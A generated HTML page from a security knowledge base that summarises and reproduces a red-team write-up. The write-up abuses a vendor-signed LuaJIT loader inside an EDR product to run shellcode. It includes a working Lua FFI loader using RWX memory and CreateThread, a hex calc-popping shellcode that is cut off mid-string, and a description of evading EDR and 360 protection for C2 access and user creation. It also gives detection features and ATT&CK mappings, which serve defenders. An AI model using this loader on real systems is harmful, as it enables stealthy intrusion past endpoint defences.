@@ -1,0 +1,244 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>挖掘某EDR组件滥用 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>挖掘某EDR组件滥用</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-04-29
+ · 作者：dddddddddd · <a href="https://xz.aliyun.com/news/92054" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：无文件攻击、LotL攻击、防御规避、持久化        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：本文是一次红队攻防演练的技术复盘（非真实攻击事件）。作者在演练内网横向阶段遭遇某信服（推测为深信服Sangfor）EDR防护，常规木马与脚本落地即被查杀，免杀后虽成功上线但主机缺乏高价值资产。作者转而审计EDR自身安装目录，发现其主体检测逻辑由Lua脚本实现，进而挖掘出带厂商有效签名的LuaJIT加载器lloader.exe，将其武器化为Shellcode加载器，构建出杀软/EDR难以处置的“签名父进程”隐蔽执行通道。文章原始标签“渗透测试”准确，内容深度契合主机安全领域的防御规避、LotL信任滥用、内存执行与持久化主题。
+
+时间线：
+1. 初始立足阶段：攻防演练中通过免杀绕过EDR查杀成功上线，但未发现可利用目标；
+2. 侦察发现阶段：本意寻找EDR目录下可利用的漏洞驱动，却意外发现大量Lua文件，确认EDR主要逻辑由Lua脚本驱动；
+3. 定位验证阶段：遍历目录下所有.exe与.dll，锁定带某信服有效数字签名的lloader.exe（标准LuaJIT环境加载器），验证其可执行任意Lua脚本且无任何脚本签名/完整性校验；
+4. 武器化阶段：编写Lua脚本，通过LuaJIT的FFI机制调用VirtualAlloc、CreateThread等Windows API，在进程内存中执行x64 Shellcode，成功弹出计算器；
+5. 实战应用阶段：注入免杀C2 Shellcode实现上线；以该签名EXE为父进程加载“加用户”程序，成功绕过360核晶防护创建本地用户（常规方式会被拦截）。
+
+攻击原理：
+1. 信任链滥用：lloader.exe携带EDR厂商有效数字签名，属于安全产品白名单进程，以其为父进程执行恶意逻辑可绕过基于签名与进程信誉的检测机制；
+2. 解释器无校验缺陷：lloader.exe作为LuaJIT加载器对传入脚本零校验，任意Lua代码均可被执行，构成理想的“隐蔽执行器”；
+3. FFI突破脚本能力边界：LuaJIT的FFI库允许Lua脚本直接声明并调用Native API（VirtualAlloc、CreateThread、WaitForSingleObject、VirtualFree），使脚本具备本地代码执行能力；
+4. 内存执行规避：Shellcode经VirtualAlloc申请RWX内存后拷贝执行，恶意载荷不以PE文件形式落盘，规避文件查杀；
+5. 行为基线掩护：EDR组件自身具备kill进程、创建进程、写注册表等高危操作行为基线，红队同类操作混入其中难以区分，形成天然检测盲区。
+
+攻击详情：
+- 目标组件：某信服EDR安装目录下的lloader.exe（LuaJIT加载器，带厂商有效数字签名）；
+- 武器化实现：Lua脚本通过ffi.cdef声明Windows API原型，以MEM_COMMIT|MEM_RESERVE标志及PAGE_RWX(0x40)保护属性申请内存，ffi.copy拷贝Shellcode后CreateThread创建线程执行并WaitForSingleObject等待完成；
+- Shellcode分析：样本为x64位置无关代码，通过GS段寄存器定位PEB→Ldr遍历模块链表定位kernel32.dll（以Unicode字符串“32”特征匹配模块名），采用ROR7循环移位哈希（指令C1 CA 07）遍历导出表解析WinExec、LoadLibraryA等API地址，在栈上构造“user32.dll”与“calc.exe”字符串后调用WinExec弹出计算器，最终调用ExitThread退出，属于经典API哈希解析型演示Shellcode；
+- 实战应用：①加载免杀C2 Shellcode实现隐蔽上线；②利用签名父进程加载加用户EXE，绕过360核晶（内核级防护）对用户创建行为的拦截，实现隐蔽维权；
+- 对抗经验：作者指出主流杀软中360对签名最敏感（历史上伪造签名即可绕过），本方案使用真实有效签名，对抗价值更高。
+
+攻击特征：
+1. 恶意操作的父进程链全程携带EDR厂商有效数字签名，进程信誉极高；
+2. 恶意逻辑以Lua脚本形式由合法签名解释器执行，最终Shellcode仅在内存中运行，无恶意PE落盘，具备无文件/内存执行属性；
+3. Lua脚本中出现ffi.cdef声明VirtualAlloc+CreateThread等敏感API组合，可作为主机侧检测特征；
+4. RWX（PAGE_RWX=0x40）内存分配+自创建线程执行Shellcode，是行为引擎可捕获的指纹；
+5. Shellcode具备经典静态特征：PEB遍历定位kernel32、ROR7导出名哈希、栈上字符串构造（“user32.dll”、“calc.exe”、“ExitThread”）；
+6. MITRE ATT&amp;CK映射：T1218签名二进制代理执行、T1059命令与脚本解释器（Lua）、T1136创建本地账户、T1027防御规避；
+7. 与“白驱动”攻击同源，属于LotL信任滥用的典型演进路径——在EDR普遍拦截驱动加载的背景下，转向挖掘可加载任意脚本且无校验的白EXE，对红队与APT组织均具高价值。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T22:05:09</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">这两天的攻防演练确实有点好玩。在内网横向的时候，碰到个硬茬——主机上挂着某信服的EDR。常规的木马和脚本一落地就被秒，免杀后成功上线,不过翻了一下没有什么好玩的.
+偶然的发现
+因为没什么可以打的,我想着EDR的安装目录时，本意是想找找看有没有什么驱动存在漏洞可以利用，但却发现一堆lua文件,有点好奇,观察下结构,发现edr的主要逻辑都是lua文件
+这引起了我的好奇，直觉告诉我：
+只要有脚本，就一定有一个对应的解释器。
+如果这个解释器是带签名的“白名单进程”，而且还没做脚本签名校验，那它就是完美的“隐蔽执行器”。
+找到那个“白”程序
+我遍历目录下所有的
+.exe
+和
+.dll
+，试图找到那个能让这些脚本跑起来的“引擎”。最后，我锁定了
+lloader.exe
+。
+查看属性：
+签名：
+带有某信服的有效数字签名。
+功能：
+极其精简。执行
+lloader.exe
+发现返回了有点lua的语句，带上lua文件 之后，后台立刻有了动作。
+这是一个标准的 LuaJIT 环境加载器。我心里暗喜，最理想的情况出现了：这个程序只负责加载 Lua 逻辑，而对于你喂给它什么样的 Lua 脚本，它完全没有校验。
+武器化:将“白进程”转化为 Shellcode加载器
+当我确认
+lloader.exe
+没有任何脚本校验逻辑后，脑子里只有一个念头,赶紧写个shellcode加载器,本来是想在lua里直接实现本地注入的,但是奈何lua语法不熟悉,索性简单实现一个加载器去加载我的shellcode 看到计算器弹出来的瞬间 我其实挺惊喜的 因为这意味着我们后渗透阶段以后干什么都有签名的父进程 对于杀软而言 这是非常难处理的 在加上这是edr的组件 因为很多edr也有kill进程,创建进程,写注册表等跟红队下类似的操作,从这方面来说 这个exe价值还是比较高的
+lua注入shellcode代码
+local ffi = require(&#34;ffi&#34;)
+
+
+ffi.cdef[[
+    typedef unsigned long  DWORD;
+    typedef void* HANDLE;
+    typedef void* LPVOID;
+    typedef const void* LPCVOID;
+    typedef size_t         SIZE_T;
+    typedef int            BOOL;
+
+    LPVOID VirtualAlloc(LPVOID lpAddress, SIZE_T dwSize, DWORD flAllocationType, DWORD flProtect);
+    HANDLE CreateThread(LPVOID lpThreadAttributes, SIZE_T dwStackSize, LPVOID lpStartAddress, LPVOID lpParameter, DWORD dwCreationFlags, DWORD *lpThreadId);
+    DWORD  WaitForSingleObject(HANDLE hHandle, DWORD dwMilliseconds);
+    BOOL   VirtualFree(LPVOID lpAddress, SIZE_T dwSize, DWORD dwFreeType);
+]]
+
+-- 常量定义
+local MEM_COMMIT  = 0x1000
+local MEM_RESERVE = 0x2000
+local PAGE_RWX    = 0x40
+local INFINITE    = 0xFFFFFFFF
+
+
+local shellcode =  &#34;\x48\x81\xEC\x00\x01\x00\x00\x65\x48\x8B\x04\x25\x60\x00\x00\x00\x48\x8B\x40\x18\x48\x8B\x40\x30\x48\x8B\x70\x10\x48\x8B\x58\x40\x48\x8B\x00\x81\x7B\x0C\x33\x00\x32\x00\x75\xEC\x48\x8B\xCE\x48\xC7\xC2\x32\x74\x91\x0C\xE8\xC0\x00\x00\x00\x4C\x8B\xF0\x48\xC7\xC3\x6C\x6C\x00\x00\x53\x48\xBB\x75\x73\x65\x72\x33\x32\x2E\x64\x53\x48\x8B\xCC\x48\x83\xEC\x18\x41\xFF\xD6\x48\x8B\xD8\x48\x8B\xCB\x48\xC7\xC2\x6A\x0A\x38\x1E\xE8\x8E\x00\x00\x00\x4C\x8B\xF0\x4D\x33\xC9\x4D\x33\xC0\x48\x33\xD2\x48\x33\xC9\x41\xFF\xD6\x48\x8B\xCE\x48\xC7\xC2\x51\x2F\xA2\x01\xE8\x6D\x00\x00\x00\x4C\x8B\xF0\x48\x33\xC0\x50\x48\xB8\x63\x61\x6C\x63\x2E\x65\x78\x65\x50\x48\x8B\xCC\x48\x83\xEC\x20\x48\xC7\xC2\x01\x00\x00\x00\x41\xFF\xD6\x48\x8B\xCE\x48\xBA\x85\xDF\xAF\xBB\x00\x00\x00\x00\xE8\x38\x00\x00\x00\x4C\x8B\xF0\x48\xC7\xC0\x61\x64\x00\x00\x50\x48\xB8\x45\x78\x69\x74\x54\x68\x72\x65\x50\x48\x8B\xCE\x48\x8B\xD4\x48\x83\xEC\x20\x41\xFF\xD6\x4C\x8B\xF0\x48\x81\xC4\x88\x01\x00\x00\x48\x83\xEC\x18\x48\x33\xC9\x41\xFF\xD6\xC3\x48\x83\xEC\x40\x56\x48\x8B\xFA\x48\x8B\xD9\x48\x8B\x73\x3C\x48\x8B\xC6\x48\xC1\xE0\x36\x48\xC1\xE8\x36\x48\x8B\xB4\x03\x88\x00\x00\x00\x48\xC1\xE6\x20\x48\xC1\xEE\x20\x48\x03\xF3\x56\x8B\x76\x20\x48\x03\xF3\x48\x33\xC9\xFF\xC9\xFF\xC1\xAD\x48\x03\xC3\x33\xD2\x80\x38\x00\x74\x0F\xC1\xCA\x07\x51\x0F\xBE\x08\x03\xD1\x59\x48\xFF\xC0\xEB\xEC\x3B\xD7\x75\xE0\x5E\x8B\x56\x24\x48\x03\xD3\x0F\xBF\x0C\x4A\x8B\x56\x1C\x48\x03\xD3\x8B\x04\
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
